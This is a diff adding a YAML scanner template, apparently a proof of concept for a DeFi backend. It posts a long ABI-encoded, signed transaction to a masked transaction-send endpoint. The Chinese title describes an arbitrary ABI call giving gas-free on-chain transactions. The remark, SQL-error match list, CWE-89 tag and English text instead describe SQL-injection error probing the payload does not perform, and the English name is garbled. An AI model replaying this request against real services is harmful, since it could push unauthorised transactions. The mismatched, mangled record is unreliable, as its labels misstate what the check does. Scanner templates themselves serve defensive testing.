@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2236
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /api/xxx/xxx/transaction/send
+    Headers: 'Content-Type: application/json;charset=UTF-8'
+    PostData: '{"chainId":"11155111","data":"0x6a7612020000000000000000000000009744c11004a16cfee68a45a69dde7913e098f4f500000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000140000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000020000000000000000000000000000000000000000000000000000000000000000847fb801be0000000000000000000000007586dd23244d51ffe7d30b6cb839bb1718fb5ced000000000000000000000000c40fa5d8cf408baa63019137033d2698377fb2430000000000000000000000000000000000000000000000000000000000d59f800000000000000000000000000000000000000000000000000000000066f61690000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000041fbe678c6f71241843079f6f32ec6fb2d9036852ee826405b859fd0b90255c08b56e5e06cabad9a075de14a3a1e2973ebb1fe737690fe15cc1f3fbbad9e5618e51c00000000000000000000000000000000000000000000000000000000000000","nonce":32}'
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+TagStatus: untagged
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 高危逻辑漏洞-Web3+Web2前端结合的ABI任意调用实现链上交易免gas
+    Description: |-
+      这次的漏洞案例依旧是Defi场景的漏洞，漏洞来源为测试环境的真实业务案例，本漏洞案例仅用于技术学习，禁止用于非法入侵行为，
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: 高危逻辑漏洞-Web3+Web2前端结合的ABI任意调用实现链上交易免gas
+  en:
+    Name: -Web3Web2ABIgas SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: -Web3Web2ABIgas
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
